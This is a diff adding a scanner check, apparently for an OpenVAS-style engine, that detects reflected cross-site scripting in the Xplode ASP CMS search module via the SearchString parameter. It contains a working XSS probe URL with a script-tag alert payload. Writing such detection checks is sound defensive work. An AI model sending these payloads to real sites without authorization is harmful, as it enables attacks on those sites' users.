@@ -1,0 +1,93 @@
+# Xplode CMS — reflected cross-site scripting in module_wrapper.asp (SearchString parameter)
+#
+# The search module of the Xplode ASP CMS, loaded through module_wrapper.asp, writes the SearchString parameter
+# into its result page without escaping it.
+#
+# Detection (QoD 70, read-only): under /cms and the web root, module_wrapper.asp must answer 200; then
+# GET <dir>/module_wrapper.asp?wrap_script=modules/Search+results/search.asp&SearchType=all&SearchString=">><script>alert('noctis<random>')</script>
+# must answer 200 with that script tag reflected unescaped.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/gb_xplode_34419.nasl (GPL-2.0-only).
+# Improvement over the NASL: the payload carries a random marker, so a page that happens to contain a fixed
+# script snippet cannot match.
+uid: 5959f0b3-323b-457c-ac1f-bf6df6cad7f4
+name: "Xplode CMS module_wrapper.asp SearchString reflected cross-site scripting"
+description: |
+  The search module that module_wrapper.asp of the Xplode ASP CMS loads reflects its SearchString parameter into
+  the result page without escaping it, which allows cross-site scripting.
+
+  This check requests module_wrapper.asp under /cms and the web root, then sends a search whose SearchString is
+  a script tag carrying a random marker. The issue is reported when the reply is HTTP 200 and returns that script
+  tag unescaped. Nothing is written to the target.
+cves: []
+severity: high
+category: xss
+confidence_base: 0.30
+tags: [xplode, cms, asp, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2009/gb_xplode_34419.nasl (GPL-2.0-only)
+  - "https://www.xplode.com/"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ tag: "<script>alert('" + m + "')</script>" }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/cms", ""]
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+
+  - id: search-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/module_wrapper.asp"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{dir}}/module_wrapper.asp?wrap_script=modules/Search+results/search.asp&SearchType=all&SearchString=%22%3E%3E{{sc.tag}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "page.status == 200"
+    store_as: resp
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: page.status == 200 && resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Xplode CMS module_wrapper.asp reflected cross-site scripting"
+        description: "A search request through module_wrapper.asp with a script tag in SearchString returned the tag unescaped: the Xplode search module reflects its input and is open to cross-site scripting."
+        remediation: "Escape SearchString in the search module, or replace the CMS with a maintained one, and do not expose it to untrusted users."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: 'GET {{dir}}/module_wrapper.asp with a script tag in SearchString reflected it unescaped'
+      stop: true
